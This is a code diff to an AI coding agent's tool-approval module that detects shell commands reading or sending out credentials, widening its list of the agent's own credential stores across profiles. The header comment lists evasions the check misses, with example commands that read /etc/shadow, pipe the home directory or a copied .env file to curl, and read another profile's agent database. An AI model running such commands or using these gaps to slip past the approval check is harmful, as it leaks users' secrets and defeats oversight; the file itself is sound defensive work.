@@ -40,6 +40,8 @@
  *   `{cat,/etc/shadow}`, `/bin/ca[t] /etc/shadow`.
  * - A directory that contains a credential location does not count as one:
  *   `tar czf - ~ | curl -T - ...`.
+ * - The stores of a named profile other than the active one are not known:
+ *   `cat ~/.omp/profiles/work/agent/agent.db` from the default profile.
  * - A secret copied to another file first is sent under that file's name:
  *   `cp .env /tmp/x && curl -F f=@/tmp/x ...`.
  * - A directory change in the last stage of a pipeline, which zsh makes in the shell itself, is not
@@ -69,10 +71,10 @@ import type { ToolApprovalDecision, ToolTier } from "@oh-my-pi/pi-agent-core";
 import { type SearchGlobTarget, searchGlobReaches, type ShellCommandOption } from "@oh-my-pi/pi-natives";
 import { getAuthBrokerTokenFilePath } from "@oh-my-pi/pi-ai/auth-broker/discover";
 import {
-	getAgentDbPath,
-	getAuthBrokerSnapshotCachePath,
+	getAgentDbPaths,
+	getAuthBrokerSnapshotCachePaths,
 	getAuthGatewayTokenPath,
-	getConfigRootDir,
+	getBaseConfigRoot,
 	splitPathAndSel,
 } from "@oh-my-pi/pi-utils";
 import { InternalUrlRouter } from "../internal-urls/router";
@@ -136,15 +138,17 @@ const SYSTEM_CREDENTIAL_FILES: Record<string, true> = {
 const DOTENV_RE = /^\.env(?:\.(?!example$|sample$|template$|dist$|defaults$)[\w.-]+)?$/;
 
 /**
- * omp's own credential stores: the agent database (auth storage), both the active one and the
- * default one under the config root when another agent directory is active, the auth-broker
- * snapshot, and the bearer tokens of the auth broker and the auth gateway.
+ * omp's own credential stores: the agent database (auth storage), the auth-broker snapshot, and the
+ * bearer tokens of the auth broker and the auth gateway, each of the active profile and of the
+ * default one, whose files stay in place while a named profile or another agent directory is active.
  */
 function ompCredentialStores(): string[] {
-	const agentDbs = new Set([getAgentDbPath(), path.join(getConfigRootDir(), "agent", "agent.db")]);
-	const stores = [...agentDbs].flatMap(db => [db, `${db}-wal`, `${db}-shm`]);
-	stores.push(getAuthBrokerSnapshotCachePath(), getAuthBrokerTokenFilePath(), getAuthGatewayTokenPath());
-	return stores;
+	const stores = new Set(getAgentDbPaths().flatMap(db => [db, `${db}-wal`, `${db}-shm`]));
+	for (const snapshot of getAuthBrokerSnapshotCachePaths()) stores.add(snapshot);
+	for (const token of [getAuthBrokerTokenFilePath(), getAuthGatewayTokenPath()]) {
+		stores.add(token).add(path.join(getBaseConfigRoot(), path.basename(token)));
+	}
+	return [...stores];
 }
 
 /** The characters that make a path component a pathname pattern the shell matches file names with. */
